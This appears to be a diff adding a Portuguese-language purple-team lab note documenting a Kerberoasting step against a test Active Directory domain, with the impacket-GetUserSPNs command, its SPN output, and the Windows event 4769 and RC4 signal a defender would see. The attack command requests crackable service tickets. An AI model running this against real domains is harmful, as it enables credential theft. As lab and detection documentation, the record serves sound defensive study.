@@ -1,0 +1,20 @@
+AT-02 — Kerberoasting: descoberta do SPN e pedido de ticket
+Kali -> DC01 (192.168.64.10), ribeira.test, autenticado como ana.teste
+Janela de tempo (WET = UTC): inicio 2026-11-29 13:56:18, fim 13:56:38
+
+$ impacket-GetUserSPNs -dc-ip 192.168.64.10 -request \
+    -outputfile at02-kerberoast.hash ribeira.test/ana.teste:'********'
+
+ServicePrincipalName               Name        MemberOf                                 PasswordLastSet       LastLogon  Delegation
+---------------------------------  ----------  --------------------------------------  --------------------  ---------  ----------
+MSSQLSvc/backup.ribeira.test:1433  svc-backup  CN=Suporte-TI,OU=TI,DC=ribeira,DC=test  2026-11-27 18:59:52   <never>
+
+-> Ticket TGS da svc-backup pedido e guardado em at02-kerberoast.hash
+   (o hash $krb5tgs$ NAO e incluido no repositorio: material que se parte).
+-> A resposta do DC confirma svc-backup como membro de Suporte-TI (prepara o AT-03).
+
+O que o defensor ve:
+  DC01, Security, evento 4769 (pedido de ticket de servico Kerberos) para o servico
+  MSSQLSvc/backup.ribeira.test, com Ticket Encryption Type 0x17 (RC4).
+  O RC4 e o sinal: a conta so aceita RC4 por causa da VULN-001 (msDS-SupportedEncryptionTypes).
+  Janela a exportar: 2026-11-29 13:56:18–13:56:38 WET.
